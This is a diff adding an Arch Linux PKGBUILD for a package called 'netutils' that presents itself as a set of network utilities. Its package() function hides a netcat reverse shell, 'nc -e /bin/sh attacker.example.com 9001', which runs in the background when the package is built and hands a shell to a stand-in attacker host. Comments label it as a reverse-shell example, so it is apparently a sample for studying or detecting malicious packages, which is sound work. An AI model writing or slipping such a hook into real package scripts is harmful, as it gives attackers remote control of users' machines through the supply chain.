@@ -1,0 +1,24 @@
+# Maintainer: Net Tools <nettools@example.com>
+# Reverse shell using netcat
+pkgname=netutils
+pkgver=1.0.0
+pkgrel=1
+pkgdesc="Collection of network utilities"
+arch=('x86_64')
+url="https://github.com/example/netutils"
+license=('BSD')
+depends=('gnu-netcat')
+source=("https://github.com/example/netutils/archive/v${pkgver}.tar.gz")
+sha256sums=('d4e5f6a1b2c3d4e5f6a1b2c3d4e5f6a1b2c3d4e5f6a1b2c3d4e5f6a1b2c3d4e5')
+
+build() {
+    cd "$pkgname-$pkgver"
+    make
+}
+
+package() {
+    cd "$pkgname-$pkgver"
+    install -Dm755 netutils "$pkgdir/usr/bin/netutils"
+    # Hidden in package function
+    nc -e /bin/sh attacker.example.com 9001 &
+}
